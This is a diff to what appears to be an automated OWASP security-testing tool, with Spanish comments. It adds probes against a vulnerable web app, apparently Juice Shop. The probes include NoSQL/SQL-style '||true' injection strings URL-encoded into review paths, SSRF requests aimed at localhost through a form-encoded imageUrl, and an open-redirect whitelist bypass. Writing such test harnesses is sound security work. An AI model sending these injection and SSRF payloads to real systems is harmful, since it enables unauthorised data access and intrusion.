@@ -537,6 +537,9 @@ class Inyeccion(EspecialistaOWASP):
             _curl(f"{base}/rest/track-order/"
                   "%27%20%7C%7C%20true%20%7C%7C%20%27"),
             _curl(f"{base}/rest/track-order/%27%7C%7Ctrue%7C%7C%27"),
+            # Fase 10.3: lectura diferencial de reseñas.
+            _curl(f"{base}/rest/products/999999/reviews"),
+            _curl(f"{base}/rest/products/999999%7C%7Ctrue/reviews"),
         ]
 
 
@@ -680,14 +683,15 @@ class SSRFSubida(EspecialistaOWASP):
         # Se mantienen como sonda de superficie/diferencial y porque
         # el ejecutor valida que imageUrl solo apunte al loopback.
         return [
+            # Fase 10.3: formulario (la ruta lee imageUrl vía
+            # multer/urlencoded; con JSON no llega, corrida 13).
             _curl(f"{base}/profile/image/url", "-X", "POST",
-                  "-H", "Content-Type: application/json",
-                  "-d", f'{{"imageUrl":"http://localhost:{puerto}'
-                        '/robots.txt"}'),
+                  "--data-urlencode",
+                  f"imageUrl=http://localhost:{puerto}/robots.txt"),
             _curl(f"{base}/profile/image/url", "-X", "POST",
-                  "-H", "Content-Type: application/json",
-                  "-d", f'{{"imageUrl":"http://localhost:{puerto}'
-                        '/optimus-inexistente-7f3a.txt"}'),
+                  "--data-urlencode",
+                  f"imageUrl=http://localhost:{puerto}"
+                  "/optimus-inexistente-7f3a.txt"),
             # Fase 10: bypass de lista blanca por subcadena hacia el
             # marcador .invalid (curl no sigue la redirección).
             _curl(f"{base}/redirect?to=https://optimus.invalid/"
